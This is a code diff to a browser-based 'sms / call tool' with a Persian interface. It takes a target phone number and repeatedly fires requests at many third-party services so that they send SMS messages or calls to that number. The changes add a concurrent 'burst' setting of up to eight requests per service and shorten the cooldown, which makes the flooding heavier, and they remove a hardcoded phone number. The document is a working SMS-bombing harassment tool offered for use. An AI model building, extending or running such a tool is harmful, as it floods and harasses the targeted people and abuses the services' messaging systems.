@@ -49,7 +49,7 @@
 <h1>sms / call tool</h1>
 
 <label for="phone">شماره هدف</label>
-<input id="phone" inputmode="tel" placeholder="09xxxxxxxxx" value="09045074491">
+<input id="phone" inputmode="tel" placeholder="09xxxxxxxxx">
 
 <label for="token">توکن گیت‌هاب (اختیاری — بدون توکن حالت مرورگری)</label>
 <input id="token" type="password" placeholder="github_pat_...">
@@ -74,6 +74,18 @@
     <label for="repeat">تکرار هر provider</label>
     <select id="repeat">
       <option>1</option><option>2</option><option>3</option><option>5</option>
+    </select>
+  </div>
+</div>
+
+<div class="row">
+  <div>
+    <label for="burst">رگبار هم‌زمان هر سرویس</label>
+    <select id="burst">
+      <option value="1">1</option>
+      <option value="2">2</option>
+      <option value="4">4</option>
+      <option value="8">8</option>
     </select>
   </div>
 </div>
@@ -257,7 +269,8 @@ async function clientLoop(sp) {
 
   const priority = list.filter(a => WORKING.has(a._k));
   const rest = list.filter(a => !WORKING.has(a._k));
-  log(`حالت مرورگری: ${list.length} سرویس (${priority.length} تای شناخته‌شده اول). هم‌زمانی ${CONCURRENCY}.`);
+  const burst = Math.max(1, parseInt($('#burst').value, 10) || 1);
+  log(`حالت مرورگری: ${list.length} سرویس (${priority.length} تای شناخته‌شده اول) · هم‌زمانی ${CONCURRENCY} · رگبار ${burst}.`);
 
   while (clientRunning) {
     const now = Date.now();
@@ -268,17 +281,19 @@ async function clientLoop(sp) {
 
     await pool(live, CONCURRENCY, async (api) => {
       if (!clientRunning) return;
-      stats.sent++;
-      const r = await fire(api, sp);
-      if (r.ok) {
-        if (r.kind === 'opaque') stats.opaque++; else stats.ok++;
-        fails.set(api._k, { n: 0, until: 0 });
-      } else {
-        stats.bad++;
-        const f = fails.get(api._k) || { n: 0, until: 0 };
-        f.n++;
-        if (f.n >= MAX_FAILS) f.until = Date.now() + COOLDOWN_MS;
-        fails.set(api._k, f);
+      const outcomes = await Promise.all(Array.from({ length: burst }, () => fire(api, sp)));
+      for (const r of outcomes) {
+        stats.sent++;
+        if (r.ok) {
+          if (r.kind === 'opaque') stats.opaque++; else stats.ok++;
+          fails.set(api._k, { n: 0, until: 0 });
+        } else {
+          stats.bad++;
+          const f = fails.get(api._k) || { n: 0, until: 0 };
+          f.n++;
+          if (f.n >= MAX_FAILS) f.until = Date.now() + COOLDOWN_MS;
+          fails.set(api._k, f);
+        }
       }
       renderStats();
     });
@@ -337,7 +352,8 @@ $('#start').addEventListener('click', async () => {
           phone: sp.local,
           mode: $('#mode').value,
           repeat: $('#repeat').value,
-          cooldown: '3'
+          burst: $('#burst').value,
+          cooldown: '2'
         }
       })
     });
